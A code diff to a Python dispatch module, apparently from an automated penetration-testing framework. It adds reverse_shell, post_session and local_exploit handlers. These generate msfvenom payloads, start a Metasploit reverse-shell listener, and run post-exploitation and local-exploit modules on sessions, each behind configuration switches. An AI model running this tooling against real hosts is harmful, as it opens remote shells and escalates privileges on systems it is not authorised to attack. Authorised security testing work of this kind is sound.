@@ -43,6 +43,9 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "rce_command": rce_command,
         "post_recon": post_recon,
         "local_privesc_check": local_privesc_check,
+        "reverse_shell": reverse_shell,
+        "post_session": post_session,
+        "local_exploit": local_exploit,
         "persistence": _persistence,
     }.get(intent.type)
     if handler is None:
@@ -599,6 +602,85 @@ def local_privesc_check(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     result.sensitive = True
     result.artifacts = {"host": host, "suid": len(suid), "capabilities": len(caps), "sudo": sudo_all}
     return result
+
+
+def reverse_shell(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_exploitation:
+        return ToolOutcome(status="failed", summary="exploitation is disabled by configuration",
+                           error="offensive.allow_exploitation is false", limitations=["no handler started"])
+    payload = intent.payload.get("payload")
+    lhost = intent.payload.get("lhost")
+    lport = intent.payload.get("lport")
+    host = _bare_host(intent.target)
+    out = ctx.artifact_dir(intent)
+    payload_file = out / "payload.bin"
+    gen = Command(label="reverse_shell_msfvenom", tool="msfvenom",
+                  argv=["-p", payload, f"LHOST={lhost}", f"LPORT={lport}", "-f", "raw", "-o", str(payload_file)],
+                  targets=[host], timeout=ctx.app.config.offensive.timeouts.get("reverse_shell", 120))
+    gen_result = ctx.run(gen, out_dir=out)
+    if not gen_result.succeeded:
+        return gen_result
+    client = ctx.msfrpc
+    if client is None:
+        return ToolOutcome(status="failed", summary="msfrpcd is not available",
+                           error="no Metasploit RPC client", limitations=["no handler started"])
+    output = client.run_console(["use exploit/multi/handler", f"set PAYLOAD {payload}",
+                                 f"set LHOST {lhost}", f"set LPORT {lport}", "run -j"], max_wait=60)
+    value = {"host": host, "payload": payload, "lhost": lhost, "lport": lport,
+             "payload_file": payload_file.name, "output": _clip(output, 2000)}
+    outcome = ToolOutcome(status="ok", summary=f"reverse-shell handler started on {lhost}:{lport} ({payload})",
+                          exit_code=0, duration_s=0.0,
+                          facts=[IntentFact("reverse_shell.listener", value, "reverse_shell")],
+                          assets=[AssetCandidate("listener", f"listener:{lhost}:{lport}", value, sensitive=True)],
+                          artifacts={"payload": payload, "lhost": lhost, "lport": lport,
+                                     "payload_file": payload_file.name})
+    outcome.sensitive = True
+    return outcome
+
+
+def post_session(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_post_exploitation:
+        return ToolOutcome(status="failed", summary="post-exploitation is disabled by configuration",
+                           error="offensive.allow_post_exploitation is false", limitations=["no post module ran"])
+    module = intent.payload.get("module")
+    session = intent.payload.get("session")
+    host = _bare_host(intent.target)
+    client = ctx.msfrpc
+    if client is None:
+        return ToolOutcome(status="failed", summary="msfrpcd is not available",
+                           error="no Metasploit RPC client", limitations=["no post module ran"])
+    output = client.run_console([f"use {module}", f"set SESSION {session}", "run"], max_wait=300)
+    value = {"module": module, "session": session, "host": host, "output": _clip(output, 8000)}
+    outcome = ToolOutcome(status="ok", summary=f"{module} on session {session} completed",
+                          exit_code=0, duration_s=0.0,
+                          facts=[IntentFact("post.module", value, "post_session")],
+                          artifacts={"module": module, "session": session})
+    outcome.sensitive = True
+    return outcome
+
+
+def local_exploit(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_exploitation:
+        return ToolOutcome(status="failed", summary="exploitation is disabled by configuration",
+                           error="offensive.allow_exploitation is false", limitations=["no exploit ran"])
+    module = intent.payload.get("module")
+    session = intent.payload.get("session")
+    lhost = intent.payload.get("lhost")
+    lport = intent.payload.get("lport")
+    host = _bare_host(intent.target)
+    client = ctx.msfrpc
+    if client is None:
+        return ToolOutcome(status="failed", summary="msfrpcd is not available",
+                           error="no Metasploit RPC client", limitations=["no exploit ran"])
+    output = client.run_console([f"use {module}", f"set SESSION {session}",
+                                 f"set LHOST {lhost}", f"set LPORT {lport}", "run"], max_wait=300)
+    value = {"module": module, "session": session, "host": host, "output": _clip(output, 8000)}
+    outcome = ToolOutcome(status="ok", summary=f"{module} on session {session} completed",
+                          exit_code=0, duration_s=0.0,
+                          facts=[IntentFact("local.exploit", value, "local_exploit")],
+                          artifacts={"module": module, "session": session})
+    outcome.sensitive = True
+    return outcome
 
 
 def _persistence(intent: Intent, ctx: ToolContext) -> ToolOutcome:
